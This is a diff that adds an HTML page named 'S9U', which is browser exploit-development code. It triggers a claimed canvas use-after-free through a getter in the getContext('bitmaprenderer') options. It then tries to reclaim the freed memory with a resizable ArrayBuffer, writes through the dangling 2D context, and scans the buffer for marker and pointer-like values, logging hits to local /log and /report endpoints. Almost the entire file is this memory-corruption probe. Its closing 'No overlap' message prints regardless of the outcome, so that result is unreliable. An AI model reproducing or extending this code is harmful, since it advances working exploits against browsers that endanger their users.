@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S9U</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent=s;}
+var BB=new ArrayBuffer(8),FF=new Float64Array(BB),UU=new Uint8Array(BB);
+function hexbuf(u8,off,len){var h="";for(var i=off+len-1;i>=off;i--)h+=("0"+u8[i].toString(16)).slice(-2);return "0x"+h;}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S9U: UAF + RAB overlap ===");
+
+// Canvas UAF
+var c=document.createElement("canvas");c.width=1;c.height=1;
+var d=null,o={};
+Object.defineProperty(o,"alpha",{get:function(){d=c.getContext("2d");return true;}});
+c.getContext("bitmaprenderer",o);
+if(!d){L("UAF fail");S("fail");return;}
+L("UAF ok");
+
+// Don't spray — freed ctx2d memory stays free
+// Grow RAB in small steps to try reclaiming it
+var rab=new ArrayBuffer(32,{maxByteLength:512});
+
+for(var step=0;step<4;step++){
+  var sz=64+step*64;
+  rab.resize(sz);
+  var u8=new Uint8Array(rab);
+  var f64=new Float64Array(rab);
+
+  // Write through dangling
+  try{d.lineWidth=1337.5+step;}catch(e){L("write err: "+e.message);continue;}
+
+  // Check RAB for the value
+  for(var i=0;i<f64.length;i++){
+    if(f64[i]>1337 && f64[i]<1342){
+      L("HIT! f64["+i+"]="+f64[i]+" sz="+sz);
+      for(var j=Math.max(0,i*8-16);j<Math.min(u8.length,i*8+24);j+=8){
+        L(" +0x"+j.toString(16)+": "+hexbuf(u8,j,8));
+      }
+    }
+  }
+
+  // Check for pointer-like values
+  for(var i=0;i<u8.length-7;i+=8){
+    if(u8[i+7]===0&&u8[i+6]===0&&u8[i+5]<2&&(u8[i+4]|u8[i+3]|u8[i+2])!==0){
+      L("ptr? +0x"+i.toString(16)+": "+hexbuf(u8,i,8));
+    }
+  }
+}
+
+L("No overlap — different allocator regions");
+
+S("done");
+L("=== S9U DONE ===");
+try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s9u"}');}catch(e){}
+}
+</script>
+</body>
+</html>
